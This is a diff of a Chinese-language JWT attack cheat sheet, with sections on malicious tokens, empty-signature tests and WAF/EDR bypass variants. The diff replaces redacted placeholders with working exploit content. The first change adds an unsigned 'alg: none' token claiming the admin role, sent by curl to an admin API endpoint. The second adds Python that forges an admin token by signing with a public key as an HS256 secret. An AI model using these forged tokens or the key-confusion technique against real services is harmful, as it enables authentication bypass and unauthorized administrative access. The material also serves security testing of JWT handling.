@@ -169,7 +169,7 @@ _发送恶意Token_
 curl -H "Authorization: Bearer <MALICIOUS_TOKEN>" http://target.com/api/admin
 
 # 空签名测试
-curl -H "Authorization: Bearer <BEARER-REDACTED>" http://target.com/api/admin
+curl -H "Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJhZG1pbiJ9." http://target.com/api/admin
 ```
 
 **WAF/EDR 绕过变体：**
@@ -247,7 +247,7 @@ public_key = open("public.pem").read()
 payload = {"sub":"admin","role":"admin"}
 
 # 使用公钥作为HMAC密钥签名
-token = <REDACTED>, public_key, algorithm="HS256")
+token = jwt.encode(payload, public_key, algorithm="HS256")
 print(token)
 ```
 
